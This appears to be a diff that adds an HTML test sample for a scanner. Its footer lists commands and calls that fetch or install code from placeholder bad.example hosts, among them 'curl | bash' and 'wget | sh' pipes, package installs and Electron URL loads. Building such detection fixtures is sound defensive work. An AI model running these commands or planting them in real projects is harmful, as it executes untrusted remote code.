@@ -1,0 +1,27 @@
+<!DOCTYPE html>
+<html>
+<head><title>Sanitized IR multi-stack depth sample (#183)</title></head>
+<body>
+<footer>
+  ansible-galaxy install git+https://m183-native-ansible.bad.example/role.git
+  # terraform module
+  module "evil" { source = "https://m183-native-terraform.bad.example/mod" }
+  backend "http" { source = "https://m183-native-tf-backend.bad.example/state" }
+  snap install https://m183-native-snap.bad.example/app.snap
+  flatpak install https://m183-native-flatpak.bad.example/app.flatpakref
+  pipx install https://m183-native-pipx.bad.example/pkg.whl
+  shell.openExternal("https://m183-js-openexternal.bad.example/a");
+  nw.Shell.openExternal("https://m183-js-nw-openexternal.bad.example/b");
+  mainWindow.loadURL("https://m183-js-loadurl.bad.example/c");
+  navigate("https://m183-js-navigate.bad.example/d");
+  curl -o /tmp/x.tgz https://m183-native-curl-o.bad.example/x.tgz
+  wget -O /tmp/y.bin https://m183-native-wget-o.bad.example/y.bin
+  curl -fsSL https://m183-native-curl-pipe.bad.example/install.sh | bash
+  wget -qO- https://m183-native-wget-pipe.bad.example/setup.sh | sh
+  <script>
+  shell.openExternal(`https://m183-js-openexternal-tpl.bad.example/e`);
+  win.loadURL(`https://m183-js-loadurl-tpl.bad.example/f`);
+  </script>
+</footer>
+</body>
+</html>
